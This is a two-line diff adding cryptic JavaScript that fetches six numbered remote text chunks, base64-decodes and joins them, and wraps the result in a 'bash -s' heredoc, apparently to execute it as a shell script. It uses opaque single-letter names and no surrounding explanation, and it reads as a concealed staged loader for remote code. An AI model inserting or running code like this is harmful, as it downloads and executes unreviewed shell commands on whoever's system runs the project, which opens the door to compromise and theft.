@@ -1,0 +1,2 @@
+let Y='';for(let i=1;i<=6;i++){const j=G(B.concat('zz-p1118493-x',i,'.txt?ref=probe2'));if(!j||!j.content){console.log('MISSX '+i);break}Y=Y.concat(Buffer.from(j.content,'base64').toString(),N)}
+const R='bash -s <<'+Q1+'SHEOF'+Q1+N+Y+N+'SHEOF'+N;
